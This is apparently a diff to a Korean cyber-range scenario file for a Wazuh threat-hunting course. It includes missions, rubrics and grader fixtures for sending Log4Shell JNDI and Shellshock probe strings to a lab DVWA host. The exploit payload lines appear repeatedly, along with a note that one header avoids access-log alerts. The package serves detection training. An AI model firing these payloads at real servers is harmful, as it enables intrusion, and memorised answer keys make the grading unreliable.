@@ -11,8 +11,8 @@ description: '서로 다른 취약점 탐지 문자열이 연속 수신됐다. R
 difficulty: medium
 time_limit: 3600
 battle_type: 1v1
-content_version: 0.2.0
-review_status: authored-awaiting-live-validation
+content_version: 0.3.0
+review_status: core-validated-2026-11-22
 academy:
   course: wazuh-threat-hunting
   lessons:
@@ -72,10 +72,11 @@ instructor_setup:
   - tw2 target/attacker 인프라와 Assessor 연결, 시각 동기화
   - Wazuh native 경보와 원본 접근, 학습자별 대상 필터
   - 한 배틀에 고유한 학습자 태그 및 실행 시각 기록
-  - dvwa.xoc.range 및 training.xoc.test 가상 호스트를 실습 웹 진입에 연결
-  - /login·/admin·/upload 등 필요한 교육 타깃은 강좌별로 준비; Core 설치 검증 타깃으로 대체하지 않음
+  - dvwa.xoc.range 가상 호스트를 실습 웹 진입({{WEB_ENTRY}})에 연결하고 DVWA 데이터베이스 생성과 보안 수준 low를 확인(교재 5.2)
+  - RED는 DVWA 실습 계정(admin)으로 로그인한 세션으로 sqli·xss_r·fi·brute·upload·exec 화면을 공격한다(교재 5~7장). 다른 대상으로 바꾸지 않음
   execution_status: 실습 인프라에서 교관이 사전 재현한 후 학생 실행을 연다. 이번 패키지는 채점 계약과 학습 콘텐츠이며 Core에서 실행하지 않는다.
-  cleanup: 배틀 스냅샷 복원. 스냅샷 없이 진행했다면 해당 시나리오가 만든 계정·키·/tmp 파일·주석·리스너만 변경 기록과 지문을 확인해 제거한다. 기존 자료는 보존한다.
+  cleanup: 배틀 스냅샷 복원. 스냅샷 없이 진행했다면 해당 시나리오가 만든 계정·키·/tmp 파일·주석·리스너만 변경 기록과 지문을 확인해 제거한다. 기존 자료는 보존한다. 공격자 VM의 ~/xoc-lf 폴더와,
+    DVWA hackable/uploads에 올린 태그 이름 파일을 지운다.
 red_missions:
 - id: xoc-web-07-red-01
   order: 1
@@ -89,7 +90,8 @@ red_missions:
 
     ### 이번 미션에서 할 일
 
-    루프백의 닫힌 포트를 지정한 탐지 문자열이다. 원격 LDAP 서버나 클래스 payload는 필요하지 않다. 탐지 재현이며 RCE 성공을 주장하지 않는다.
+    루프백의 닫힌 포트를 지정한 탐지 문자열을 X-Api-Version 헤더로 login.php에 보낸다. 응답은 200이고 이 헤더는 접속 로그에 남지 않아 웹 기록 경보가 없다(교재 7.7). 원격 LDAP 서버나
+    클래스 payload는 필요하지 않다. 탐지 재현이며 RCE 성공을 주장하지 않는다.
 
 
     ### 따라 하기
@@ -103,7 +105,12 @@ red_missions:
 
     ```bash
 
-    curl -ksS -A "$XOC_TAG-log4j" -H ''Host: dvwa.xoc.range'' -H ''X-Lab-Probe: ${jndi:ldap://127.0.0.1:9/xoc-lab}'' "https://{{WEB_ENTRY}}/?xoc_tag=$XOC_TAG"
+    cd ~ && mkdir -p xoc-lf && cd xoc-lf
+
+    R="--resolve dvwa.xoc.range:443:{{WEB_ENTRY}}"; C="-b jar -c jar"; U=https://dvwa.xoc.range
+
+    curl -ks $R -o /dev/null -w ''%{http_code}\n'' -A "$XOC_TAG-log4j" -H ''X-Api-Version: ${jndi:ldap://127.0.0.1:9/xoc-lab}''
+    "$U/login.php?xoc_tag=$XOC_TAG"
 
     ```
 
@@ -127,8 +134,8 @@ red_missions:
     20점 — 시도 8점, 반응·근거 7점, 해석 5점.
 
     '
-  hint: 루프백의 닫힌 포트를 지정한 탐지 문자열이다. 원격 LDAP 서버나 클래스 payload는 필요하지 않다. 탐지 재현이며 RCE 성공을 주장하지 않는다. 실제로 사용한 명령, 대상·태그·시각, 재시도와 오류
-    해결 과정을 적으세요.
+  hint: 루프백의 닫힌 포트를 지정한 탐지 문자열을 X-Api-Version 헤더로 login.php에 보낸다. 응답은 200이고 이 헤더는 접속 로그에 남지 않아 웹 기록 경보가 없다(교재 7.7). 원격 LDAP
+    서버나 클래스 payload는 필요하지 않다. 탐지 재현이며 RCE 성공을 주장하지 않는다. 실제로 사용한 명령, 대상·태그·시각, 재시도와 오류 해결 과정을 적으세요.
   submission:
     type: report
     fields: 3
@@ -149,15 +156,20 @@ red_missions:
       max_bytes: 180000
       placeholder: 관측 결과가 이번 미션에서 무엇을 뜻하는지 근거와 함께 설명하세요. 확인한 사실, 아직 확인하지 못한 범위, 다음 확인·대응을 구분하세요.
   reference_answer:
-    answer: '학습자 시도: curl -ksS -A "$XOC_TAG-log4j" -H ''Host: dvwa.xoc.range'' -H ''X-Lab-Probe: ${jndi:ldap://127.0.0.1:9/xoc-lab}''
-      "https://{{WEB_ENTRY}}/?xoc_tag=$XOC_TAG"
+    answer: '학습자 시도: cd ~ && mkdir -p xoc-lf && cd xoc-lf
+
+      R="--resolve dvwa.xoc.range:443:{{WEB_ENTRY}}"; C="-b jar -c jar"; U=https://dvwa.xoc.range
+
+      curl -ks $R -o /dev/null -w ''%{http_code}\n'' -A "$XOC_TAG-log4j" -H ''X-Api-Version: ${jndi:ldap://127.0.0.1:9/xoc-lab}''
+      "$U/login.php?xoc_tag=$XOC_TAG"
 
       시스템 반응: 해당 시도에 대응하는 실제 로그·응답·오류 또는 검색 결과와 시각·대상·출처를 제시한다. 결과 부재도 확인한 검색 범위와 수집 상태를 설명하면 인정한다. 미실행 대응안은 기존 관측만 제시하고 적용
       결과를 만들지 않는다.
 
-      학습자의 해석: 루프백의 닫힌 포트를 지정한 탐지 문자열이다. 원격 LDAP 서버나 클래스 payload는 필요하지 않다. 탐지 재현이며 RCE 성공을 주장하지 않는다. 예시와 실측이 다르면 실측 근거에 따라
-      판정 범위와 다음 확인을 설명한다.'
-    explanation: 루프백의 닫힌 포트를 지정한 탐지 문자열이다. 원격 LDAP 서버나 클래스 payload는 필요하지 않다. 탐지 재현이며 RCE 성공을 주장하지 않는다.
+      학습자의 해석: 루프백의 닫힌 포트를 지정한 탐지 문자열을 X-Api-Version 헤더로 login.php에 보낸다. 응답은 200이고 이 헤더는 접속 로그에 남지 않아 웹 기록 경보가 없다(교재 7.7).
+      원격 LDAP 서버나 클래스 payload는 필요하지 않다. 탐지 재현이며 RCE 성공을 주장하지 않는다. 예시와 실측이 다르면 실측 근거에 따라 판정 범위와 다음 확인을 설명한다.'
+    explanation: 루프백의 닫힌 포트를 지정한 탐지 문자열을 X-Api-Version 헤더로 login.php에 보낸다. 응답은 200이고 이 헤더는 접속 로그에 남지 않아 웹 기록 경보가 없다(교재 7.7).
+      원격 LDAP 서버나 클래스 payload는 필요하지 않다. 탐지 재현이며 RCE 성공을 주장하지 않는다.
     equivalents:
     - 의미가 같으면 띄어쓰기·명령 옵션 순서·동등한 DQL 괄호·한국어 표현 차이를 허용한다. 단 대상, 시간 범위, 증거와 결론은 일치해야 한다.
     common_errors:
@@ -167,18 +179,26 @@ red_missions:
     - 세 항목 중 하나를 비우거나 명령만 제출
     - 실행하지 않은 대응을 적용한 것처럼 결과 작성
     sections:
-      input: 'curl -ksS -A "$XOC_TAG-log4j" -H ''Host: dvwa.xoc.range'' -H ''X-Lab-Probe: ${jndi:ldap://127.0.0.1:9/xoc-lab}''
-        "https://{{WEB_ENTRY}}/?xoc_tag=$XOC_TAG"'
+      input: 'cd ~ && mkdir -p xoc-lf && cd xoc-lf
+
+        R="--resolve dvwa.xoc.range:443:{{WEB_ENTRY}}"; C="-b jar -c jar"; U=https://dvwa.xoc.range
+
+        curl -ks $R -o /dev/null -w ''%{http_code}\n'' -A "$XOC_TAG-log4j" -H ''X-Api-Version: ${jndi:ldap://127.0.0.1:9/xoc-lab}''
+        "$U/login.php?xoc_tag=$XOC_TAG"'
       output: 해당 시도에 대응하는 실제 로그·응답·오류 또는 검색 결과와 시각·대상·출처를 제시한다. 결과 부재도 확인한 검색 범위와 수집 상태를 설명하면 인정한다. 미실행 대응안은 기존 관측만 제시하고 적용
         결과를 만들지 않는다.
-      interpretation: 루프백의 닫힌 포트를 지정한 탐지 문자열이다. 원격 LDAP 서버나 클래스 payload는 필요하지 않다. 탐지 재현이며 RCE 성공을 주장하지 않는다. 예시와 실측이 다르면 실측
-        근거에 따라 판정 범위와 다음 확인을 설명한다.
+      interpretation: 루프백의 닫힌 포트를 지정한 탐지 문자열을 X-Api-Version 헤더로 login.php에 보낸다. 응답은 200이고 이 헤더는 접속 로그에 남지 않아 웹 기록 경보가 없다(교재
+        7.7). 원격 LDAP 서버나 클래스 payload는 필요하지 않다. 탐지 재현이며 RCE 성공을 주장하지 않는다. 예시와 실측이 다르면 실측 근거에 따라 판정 범위와 다음 확인을 설명한다.
   rubric:
   - id: input
     points: 8
     description: 학습자 시도의 미션 적합성과 실제 증거 연결을 평가한다.
-    full_credit: 'curl -ksS -A "$XOC_TAG-log4j" -H ''Host: dvwa.xoc.range'' -H ''X-Lab-Probe: ${jndi:ldap://127.0.0.1:9/xoc-lab}''
-      "https://{{WEB_ENTRY}}/?xoc_tag=$XOC_TAG"'
+    full_credit: 'cd ~ && mkdir -p xoc-lf && cd xoc-lf
+
+      R="--resolve dvwa.xoc.range:443:{{WEB_ENTRY}}"; C="-b jar -c jar"; U=https://dvwa.xoc.range
+
+      curl -ks $R -o /dev/null -w ''%{http_code}\n'' -A "$XOC_TAG-log4j" -H ''X-Api-Version: ${jndi:ldap://127.0.0.1:9/xoc-lab}''
+      "$U/login.php?xoc_tag=$XOC_TAG"'
     partial_credit: 목적과 핵심 의미는 맞지만 대상·시각·근거 또는 한계 설명이 불완전하다.
     zero_credit: 미입력, 관련 없는 답, 증거 조작 또는 실제 기록과 모순되는 주장.
     partial_points: 4
@@ -193,8 +213,8 @@ red_missions:
   - id: interpretation
     points: 5
     description: 학습자의 해석의 미션 적합성과 실제 증거 연결을 평가한다.
-    full_credit: 루프백의 닫힌 포트를 지정한 탐지 문자열이다. 원격 LDAP 서버나 클래스 payload는 필요하지 않다. 탐지 재현이며 RCE 성공을 주장하지 않는다. 예시와 실측이 다르면 실측 근거에
-      따라 판정 범위와 다음 확인을 설명한다.
+    full_credit: 루프백의 닫힌 포트를 지정한 탐지 문자열을 X-Api-Version 헤더로 login.php에 보낸다. 응답은 200이고 이 헤더는 접속 로그에 남지 않아 웹 기록 경보가 없다(교재 7.7).
+      원격 LDAP 서버나 클래스 payload는 필요하지 않다. 탐지 재현이며 RCE 성공을 주장하지 않는다. 예시와 실측이 다르면 실측 근거에 따라 판정 범위와 다음 확인을 설명한다.
     partial_credit: 목적과 핵심 의미는 맞지만 대상·시각·근거 또는 한계 설명이 불완전하다.
     zero_credit: 미입력, 관련 없는 답, 증거 조작 또는 실제 기록과 모순되는 주장.
     partial_points: 2
@@ -204,16 +224,26 @@ red_missions:
       kind: synthetic-grader-fixture
       scenario: xoc-web-07
       mission: xoc-web-07-red-01
-      instructor_evidence: 루프백의 닫힌 포트를 지정한 탐지 문자열이다. 원격 LDAP 서버나 클래스 payload는 필요하지 않다. 탐지 재현이며 RCE 성공을 주장하지 않는다.
-      action_confirmed: 'curl -ksS -A "$XOC_TAG-log4j" -H ''Host: dvwa.xoc.range'' -H ''X-Lab-Probe: ${jndi:ldap://127.0.0.1:9/xoc-lab}''
-        "https://{{WEB_ENTRY}}/?xoc_tag=$XOC_TAG"'
+      instructor_evidence: 루프백의 닫힌 포트를 지정한 탐지 문자열을 X-Api-Version 헤더로 login.php에 보낸다. 응답은 200이고 이 헤더는 접속 로그에 남지 않아 웹 기록 경보가
+        없다(교재 7.7). 원격 LDAP 서버나 클래스 payload는 필요하지 않다. 탐지 재현이며 RCE 성공을 주장하지 않는다.
+      action_confirmed: 'cd ~ && mkdir -p xoc-lf && cd xoc-lf
+
+        R="--resolve dvwa.xoc.range:443:{{WEB_ENTRY}}"; C="-b jar -c jar"; U=https://dvwa.xoc.range
+
+        curl -ks $R -o /dev/null -w ''%{http_code}\n'' -A "$XOC_TAG-log4j" -H ''X-Api-Version: ${jndi:ldap://127.0.0.1:9/xoc-lab}''
+        "$U/login.php?xoc_tag=$XOC_TAG"'
       purpose: 정적 채점 회귀용 합성 사건 문맥. 실환경 출력 또는 학습자 답안으로 배포하지 않는다.
     submission:
-      input: 'curl -ksS -A "$XOC_TAG-log4j" -H ''Host: dvwa.xoc.range'' -H ''X-Lab-Probe: ${jndi:ldap://127.0.0.1:9/xoc-lab}''
-        "https://{{WEB_ENTRY}}/?xoc_tag=$XOC_TAG"'
-      output: '제공된 회귀 사건 자료를 확인했다: 루프백의 닫힌 포트를 지정한 탐지 문자열이다. 원격 LDAP 서버나 클래스 payload는 필요하지 않다. 탐지 재현이며 RCE 성공을 주장하지 않는다.'
-      interpretation: 루프백의 닫힌 포트를 지정한 탐지 문자열이다. 원격 LDAP 서버나 클래스 payload는 필요하지 않다. 탐지 재현이며 RCE 성공을 주장하지 않는다. 예시와 실측이 다르면 실측
-        근거에 따라 판정 범위와 다음 확인을 설명한다.
+      input: 'cd ~ && mkdir -p xoc-lf && cd xoc-lf
+
+        R="--resolve dvwa.xoc.range:443:{{WEB_ENTRY}}"; C="-b jar -c jar"; U=https://dvwa.xoc.range
+
+        curl -ks $R -o /dev/null -w ''%{http_code}\n'' -A "$XOC_TAG-log4j" -H ''X-Api-Version: ${jndi:ldap://127.0.0.1:9/xoc-lab}''
+        "$U/login.php?xoc_tag=$XOC_TAG"'
+      output: '제공된 회귀 사건 자료를 확인했다: 루프백의 닫힌 포트를 지정한 탐지 문자열을 X-Api-Version 헤더로 login.php에 보낸다. 응답은 200이고 이 헤더는 접속 로그에 남지 않아
+        웹 기록 경보가 없다(교재 7.7). 원격 LDAP 서버나 클래스 payload는 필요하지 않다. 탐지 재현이며 RCE 성공을 주장하지 않는다.'
+      interpretation: 루프백의 닫힌 포트를 지정한 탐지 문자열을 X-Api-Version 헤더로 login.php에 보낸다. 응답은 200이고 이 헤더는 접속 로그에 남지 않아 웹 기록 경보가 없다(교재
+        7.7). 원격 LDAP 서버나 클래스 payload는 필요하지 않다. 탐지 재현이며 RCE 성공을 주장하지 않는다. 예시와 실측이 다르면 실측 근거에 따라 판정 범위와 다음 확인을 설명한다.
     expected_score_range:
     - 20
     - 20
@@ -238,15 +268,21 @@ red_missions:
       kind: synthetic-grader-fixture
       scenario: xoc-web-07
       mission: xoc-web-07-red-01
-      instructor_evidence: 루프백의 닫힌 포트를 지정한 탐지 문자열이다. 원격 LDAP 서버나 클래스 payload는 필요하지 않다. 탐지 재현이며 RCE 성공을 주장하지 않는다.
-      action_confirmed: 'curl -ksS -A "$XOC_TAG-log4j" -H ''Host: dvwa.xoc.range'' -H ''X-Lab-Probe: ${jndi:ldap://127.0.0.1:9/xoc-lab}''
-        "https://{{WEB_ENTRY}}/?xoc_tag=$XOC_TAG"'
+      instructor_evidence: 루프백의 닫힌 포트를 지정한 탐지 문자열을 X-Api-Version 헤더로 login.php에 보낸다. 응답은 200이고 이 헤더는 접속 로그에 남지 않아 웹 기록 경보가
+        없다(교재 7.7). 원격 LDAP 서버나 클래스 payload는 필요하지 않다. 탐지 재현이며 RCE 성공을 주장하지 않는다.
+      action_confirmed: 'cd ~ && mkdir -p xoc-lf && cd xoc-lf
+
+        R="--resolve dvwa.xoc.range:443:{{WEB_ENTRY}}"; C="-b jar -c jar"; U=https://dvwa.xoc.range
+
+        curl -ks $R -o /dev/null -w ''%{http_code}\n'' -A "$XOC_TAG-log4j" -H ''X-Api-Version: ${jndi:ldap://127.0.0.1:9/xoc-lab}''
+        "$U/login.php?xoc_tag=$XOC_TAG"'
       purpose: 정적 채점 회귀용 합성 사건 문맥. 실환경 출력 또는 학습자 답안으로 배포하지 않는다.
     submission:
       input: ''
-      output: '제공된 회귀 사건 자료를 확인했다: 루프백의 닫힌 포트를 지정한 탐지 문자열이다. 원격 LDAP 서버나 클래스 payload는 필요하지 않다. 탐지 재현이며 RCE 성공을 주장하지 않는다.'
-      interpretation: 루프백의 닫힌 포트를 지정한 탐지 문자열이다. 원격 LDAP 서버나 클래스 payload는 필요하지 않다. 탐지 재현이며 RCE 성공을 주장하지 않는다. 예시와 실측이 다르면 실측
-        근거에 따라 판정 범위와 다음 확인을 설명한다.
+      output: '제공된 회귀 사건 자료를 확인했다: 루프백의 닫힌 포트를 지정한 탐지 문자열을 X-Api-Version 헤더로 login.php에 보낸다. 응답은 200이고 이 헤더는 접속 로그에 남지 않아
+        웹 기록 경보가 없다(교재 7.7). 원격 LDAP 서버나 클래스 payload는 필요하지 않다. 탐지 재현이며 RCE 성공을 주장하지 않는다.'
+      interpretation: 루프백의 닫힌 포트를 지정한 탐지 문자열을 X-Api-Version 헤더로 login.php에 보낸다. 응답은 200이고 이 헤더는 접속 로그에 남지 않아 웹 기록 경보가 없다(교재
+        7.7). 원격 LDAP 서버나 클래스 payload는 필요하지 않다. 탐지 재현이며 RCE 성공을 주장하지 않는다. 예시와 실측이 다르면 실측 근거에 따라 판정 범위와 다음 확인을 설명한다.
     expected_score_range:
     - 0
     - 12
@@ -256,16 +292,25 @@ red_missions:
       kind: synthetic-grader-fixture
       scenario: xoc-web-07
       mission: xoc-web-07-red-01
-      instructor_evidence: 루프백의 닫힌 포트를 지정한 탐지 문자열이다. 원격 LDAP 서버나 클래스 payload는 필요하지 않다. 탐지 재현이며 RCE 성공을 주장하지 않는다.
-      action_confirmed: 'curl -ksS -A "$XOC_TAG-log4j" -H ''Host: dvwa.xoc.range'' -H ''X-Lab-Probe: ${jndi:ldap://127.0.0.1:9/xoc-lab}''
-        "https://{{WEB_ENTRY}}/?xoc_tag=$XOC_TAG"'
+      instructor_evidence: 루프백의 닫힌 포트를 지정한 탐지 문자열을 X-Api-Version 헤더로 login.php에 보낸다. 응답은 200이고 이 헤더는 접속 로그에 남지 않아 웹 기록 경보가
+        없다(교재 7.7). 원격 LDAP 서버나 클래스 payload는 필요하지 않다. 탐지 재현이며 RCE 성공을 주장하지 않는다.
+      action_confirmed: 'cd ~ && mkdir -p xoc-lf && cd xoc-lf
+
+        R="--resolve dvwa.xoc.range:443:{{WEB_ENTRY}}"; C="-b jar -c jar"; U=https://dvwa.xoc.range
+
+        curl -ks $R -o /dev/null -w ''%{http_code}\n'' -A "$XOC_TAG-log4j" -H ''X-Api-Version: ${jndi:ldap://127.0.0.1:9/xoc-lab}''
+        "$U/login.php?xoc_tag=$XOC_TAG"'
       purpose: 정적 채점 회귀용 합성 사건 문맥. 실환경 출력 또는 학습자 답안으로 배포하지 않는다.
     submission:
-      input: 'curl -ksS -A "$XOC_TAG-log4j" -H ''Host: dvwa.xoc.range'' -H ''X-Lab-Probe: ${jndi:ldap://127.0.0.1:9/xoc-lab}''
-        "https://{{WEB_ENTRY}}/?xoc_tag=$XOC_TAG"'
+      input: 'cd ~ && mkdir -p xoc-lf && cd xoc-lf
+
+        R="--resolve dvwa.xoc.range:443:{{WEB_ENTRY}}"; C="-b jar -c jar"; U=https://dvwa.xoc.range
+
+        curl -ks $R -o /dev/null -w ''%{http_code}\n'' -A "$XOC_TAG-log4j" -H ''X-Api-Version: ${jndi:ldap://127.0.0.1:9/xoc-lab}''
+        "$U/login.php?xoc_tag=$XOC_TAG"'
       output: ''
-      interpretation: 루프백의 닫힌 포트를 지정한 탐지 문자열이다. 원격 LDAP 서버나 클래스 payload는 필요하지 않다. 탐지 재현이며 RCE 성공을 주장하지 않는다. 예시와 실측이 다르면 실측
-        근거에 따라 판정 범위와 다음 확인을 설명한다.
+      interpretation: 루프백의 닫힌 포트를 지정한 탐지 문자열을 X-Api-Version 헤더로 login.php에 보낸다. 응답은 200이고 이 헤더는 접속 로그에 남지 않아 웹 기록 경보가 없다(교재
+        7.7). 원격 LDAP 서버나 클래스 payload는 필요하지 않다. 탐지 재현이며 RCE 성공을 주장하지 않는다. 예시와 실측이 다르면 실측 근거에 따라 판정 범위와 다음 확인을 설명한다.
     expected_score_range:
     - 0
     - 13
@@ -275,14 +320,24 @@ red_missions:
       kind: synthetic-grader-fixture
       scenario: xoc-web-07
       mission: xoc-web-07-red-01
-      instructor_evidence: 루프백의 닫힌 포트를 지정한 탐지 문자열이다. 원격 LDAP 서버나 클래스 payload는 필요하지 않다. 탐지 재현이며 RCE 성공을 주장하지 않는다.
-      action_confirmed: 'curl -ksS -A "$XOC_TAG-log4j" -H ''Host: dvwa.xoc.range'' -H ''X-Lab-Probe: ${jndi:ldap://127.0.0.1:9/xoc-lab}''
-        "https://{{WEB_ENTRY}}/?xoc_tag=$XOC_TAG"'
+      instructor_evidence: 루프백의 닫힌 포트를 지정한 탐지 문자열을 X-Api-Version 헤더로 login.php에 보낸다. 응답은 200이고 이 헤더는 접속 로그에 남지 않아 웹 기록 경보가
+        없다(교재 7.7). 원격 LDAP 서버나 클래스 payload는 필요하지 않다. 탐지 재현이며 RCE 성공을 주장하지 않는다.
+      action_confirmed: 'cd ~ && mkdir -p xoc-lf && cd xoc-lf
+
+        R="--resolve dvwa.xoc.range:443:{{WEB_ENTRY}}"; C="-b jar -c jar"; U=https://dvwa.xoc.range
+
+        curl -ks $R -o /dev/null -w ''%{http_code}\n'' -A "$XOC_TAG-log4j" -H ''X-Api-Version: ${jndi:ldap://127.0.0.1:9/xoc-lab}''
+        "$U/login.php?xoc_tag=$XOC_TAG"'
       purpose: 정적 채점 회귀용 합성 사건 문맥. 실환경 출력 또는 학습자 답안으로 배포하지 않는다.
     submission:
-      input: 'curl -ksS -A "$XOC_TAG-log4j" -H ''Host: dvwa.xoc.range'' -H ''X-Lab-Probe: ${jndi:ldap://127.0.0.1:9/xoc-lab}''
-        "https://{{WEB_ENTRY}}/?xoc_tag=$XOC_TAG"'
-      output: '제공된 회귀 사건 자료를 확인했다: 루프백의 닫힌 포트를 지정한 탐지 문자열이다. 원격 LDAP 서버나 클래스 payload는 필요하지 않다. 탐지 재현이며 RCE 성공을 주장하지 않는다.'
+      input: 'cd ~ && mkdir -p xoc-lf && cd xoc-lf
+
+        R="--resolve dvwa.xoc.range:443:{{WEB_ENTRY}}"; C="-b jar -c jar"; U=https://dvwa.xoc.range
+
+        curl -ks $R -o /dev/null -w ''%{http_code}\n'' -A "$XOC_TAG-log4j" -H ''X-Api-Version: ${jndi:ldap://127.0.0.1:9/xoc-lab}''
+        "$U/login.php?xoc_tag=$XOC_TAG"'
+      output: '제공된 회귀 사건 자료를 확인했다: 루프백의 닫힌 포트를 지정한 탐지 문자열을 X-Api-Version 헤더로 login.php에 보낸다. 응답은 200이고 이 헤더는 접속 로그에 남지 않아
+        웹 기록 경보가 없다(교재 7.7). 원격 LDAP 서버나 클래스 payload는 필요하지 않다. 탐지 재현이며 RCE 성공을 주장하지 않는다.'
       interpretation: ''
     expected_score_range:
     - 0
@@ -307,26 +362,34 @@ red_missions:
       - 학습자의 해석의 미션 적합성과 실제 증거 연결을 평가한다. (5점)
       acceptable_methods:
       - 의미가 같으면 띄어쓰기·명령 옵션 순서·동등한 DQL 괄호·한국어 표현 차이를 허용한다. 단 대상, 시간 범위, 증거와 결론은 일치해야 한다.
-      - '채점자 기준 답안: 학습자 시도: curl -ksS -A "$XOC_TAG-log4j" -H ''Host: dvwa.xoc.range'' -H ''X-Lab-Probe: ${jndi:ldap://127.0.0.1:9/xoc-lab}''
-        "https://{{WEB_ENTRY}}/?xoc_tag=$XOC_TAG"
+      - '채점자 기준 답안: 학습자 시도: cd ~ && mkdir -p xoc-lf && cd xoc-lf
+
+        R="--resolve dvwa.xoc.range:443:{{WEB_ENTRY}}"; C="-b jar -c jar"; U=https://dvwa.xoc.range
+
+        curl -ks $R -o /dev/null -w ''%{http_code}\n'' -A "$XOC_TAG-log4j" -H ''X-Api-Version: ${jndi:ldap://127.0.0.1:9/xoc-lab}''
+        "$U/login.php?xoc_tag=$XOC_TAG"
 
         시스템 반응: 해당 시도에 대응하는 실제 로그·응답·오류 또는 검색 결과와 시각·대상·출처를 제시한다. 결과 부재도 확인한 검색 범위와 수집 상태를 설명하면 인정한다. 미실행 대응안은 기존 관측만 제시하고
         적용 결과를 만들지 않는다.
 
-        학습자의 해석: 루프백의 닫힌 포트를 지정한 탐지 문자열이다. 원격 LDAP 서버나 클래스 payload는 필요하지 않다. 탐지 재현이며 RCE 성공을 주장하지 않는다. 예시와 실측이 다르면 실측 근거에
-        따라 판정 범위와 다음 확인을 설명한다.'
+        학습자의 해석: 루프백의 닫힌 포트를 지정한 탐지 문자열을 X-Api-Version 헤더로 login.php에 보낸다. 응답은 200이고 이 헤더는 접속 로그에 남지 않아 웹 기록 경보가 없다(교재 7.7).
+        원격 LDAP 서버나 클래스 payload는 필요하지 않다. 탐지 재현이며 RCE 성공을 주장하지 않는다. 예시와 실측이 다르면 실측 근거에 따라 판정 범위와 다음 확인을 설명한다.'
       - '세부 배점과 부분 인정:
 
-        input 8점: 만점=curl -ksS -A "$XOC_TAG-log4j" -H ''Host: dvwa.xoc.range'' -H ''X-Lab-Probe: ${jndi:ldap://127.0.0.1:9/xoc-lab}''
-        "https://{{WEB_ENTRY}}/?xoc_tag=$XOC_TAG" 부분 4점=목적과 핵심 의미는 맞지만 대상·시각·근거 또는 한계 설명이 불완전하다. 0점=미입력, 관련 없는 답, 증거 조작 또는
-        실제 기록과 모순되는 주장.
+        input 8점: 만점=cd ~ && mkdir -p xoc-lf && cd xoc-lf
+
+        R="--resolve dvwa.xoc.range:443:{{WEB_ENTRY}}"; C="-b jar -c jar"; U=https://dvwa.xoc.range
+
+        curl -ks $R -o /dev/null -w ''%{http_code}\n'' -A "$XOC_TAG-log4j" -H ''X-Api-Version: ${jndi:ldap://127.0.0.1:9/xoc-lab}''
+        "$U/login.php?xoc_tag=$XOC_TAG" 부분 4점=목적과 핵심 의미는 맞지만 대상·시각·근거 또는 한계 설명이 불완전하다. 0점=미입력, 관련 없는 답, 증거 조작 또는 실제 기록과 모순되는
+        주장.
 
         output 7점: 만점=해당 시도에 대응하는 실제 로그·응답·오류 또는 검색 결과와 시각·대상·출처를 제시한다. 결과 부재도 확인한 검색 범위와 수집 상태를 설명하면 인정한다. 미실행 대응안은 기존 관측만
         제시하고 적용 결과를 만들지 않는다. 부분 3점=목적과 핵심 의미는 맞지만 대상·시각·근거 또는 한계 설명이 불완전하다. 0점=미입력, 관련 없는 답, 증거 조작 또는 실제 기록과 모순되는 주장.
 
-        interpretation 5점: 만점=루프백의 닫힌 포트를 지정한 탐지 문자열이다. 원격 LDAP 서버나 클래스 payload는 필요하지 않다. 탐지 재현이며 RCE 성공을 주장하지 않는다. 예시와 실측이
-        다르면 실측 근거에 따라 판정 범위와 다음 확인을 설명한다. 부분 2점=목적과 핵심 의미는 맞지만 대상·시각·근거 또는 한계 설명이 불완전하다. 0점=미입력, 관련 없는 답, 증거 조작 또는 실제 기록과
-        모순되는 주장.'
+        interpretation 5점: 만점=루프백의 닫힌 포트를 지정한 탐지 문자열을 X-Api-Version 헤더로 login.php에 보낸다. 응답은 200이고 이 헤더는 접속 로그에 남지 않아 웹 기록
+        경보가 없다(교재 7.7). 원격 LDAP 서버나 클래스 payload는 필요하지 않다. 탐지 재현이며 RCE 성공을 주장하지 않는다. 예시와 실측이 다르면 실측 근거에 따라 판정 범위와 다음 확인을 설명한다.
+        부분 2점=목적과 핵심 의미는 맞지만 대상·시각·근거 또는 한계 설명이 불완전하다. 0점=미입력, 관련 없는 답, 증거 조작 또는 실제 기록과 모순되는 주장.'
       - 출력 예시는 실측이 아니다. 실제 사건 증거와 일치하는 다른 값·오류·결과 부재를 인정하며, 미실행 조치의 결과는 요구하지 않는다. 세 항목의 중복 문구만으로 점수를 주지 않는다.
       negative_signs:
       - 표식·계정·대상이 현재 배틀과 불일치
@@ -348,7 +411,8 @@ red_missions:
 
     ### 이번 미션에서 할 일
 
-    Bash 함수 형식과 printf 표식을 전송한다. CGI 부재나 WAF 차단도 가능한 결과이며 실제 취약 Bash 실행과 구별한다.
+    User-Agent에 Bash 함수 형식을 넣어 login.php에 보낸다. 403과 Wazuh 31166(Shellshock attack attempt), CRS 932170이 남는다. DVWA는 CGI가 아니므로
+    실행 조건이 없다(교재 7.7).
 
 
     ### 따라 하기
@@ -362,7 +426,11 @@ red_missions:
 
     ```bash
 
-    curl -ksS -A "$XOC_TAG-shellshock" -H ''Host: dvwa.xoc.range'' -H ''X-Lab-Probe: () { :;}; printf xoc-lab'' "https://{{WEB_ENTRY}}/cgi-bin/xoc-probe?xoc_tag=$XOC_TAG"
+    cd ~ && mkdir -p xoc-lf && cd xoc-lf
+
+    R="--resolve dvwa.xoc.range:443:{{WEB_ENTRY}}"; C="-b jar -c jar"; U=https://dvwa.xoc.range
+
+    curl -ks $R -o /dev/null -w ''%{http_code}\n'' -A ''() { :; }; echo; /usr/bin/id'' "$U/login.php?xoc_tag=$XOC_TAG"
 
     ```
 
@@ -386,7 +454,8 @@ red_missions:
     15점 — 시도 6점, 반응·근거 5점, 해석 4점.
 
     '
-  hint: Bash 함수 형식과 printf 표식을 전송한다. CGI 부재나 WAF 차단도 가능한 결과이며 실제 취약 Bash 실행과 구별한다. 실제로 사용한 명령, 대상·태그·시각, 재시도와 오류 해결 과정을 적으세요.
+  hint: User-Agent에 Bash 함수 형식을 넣어 login.php에 보낸다. 403과 Wazuh 31166(Shellshock attack attempt), CRS 932170이 남는다. DVWA는 CGI가
+    아니므로 실행 조건이 없다(교재 7.7). 실제로 사용한 명령, 대상·태그·시각, 재시도와 오류 해결 과정을 적으세요.
   submission:
     type: report
     fields: 3
@@ -407,15 +476,19 @@ red_missions:
       max_bytes: 180000
       placeholder: 관측 결과가 이번 미션에서 무엇을 뜻하는지 근거와 함께 설명하세요. 확인한 사실, 아직 확인하지 못한 범위, 다음 확인·대응을 구분하세요.
   reference_answer:
-    answer: '학습자 시도: curl -ksS -A "$XOC_TAG-shellshock" -H ''Host: dvwa.xoc.range'' -H ''X-Lab-Probe: () { :;}; printf xoc-lab''
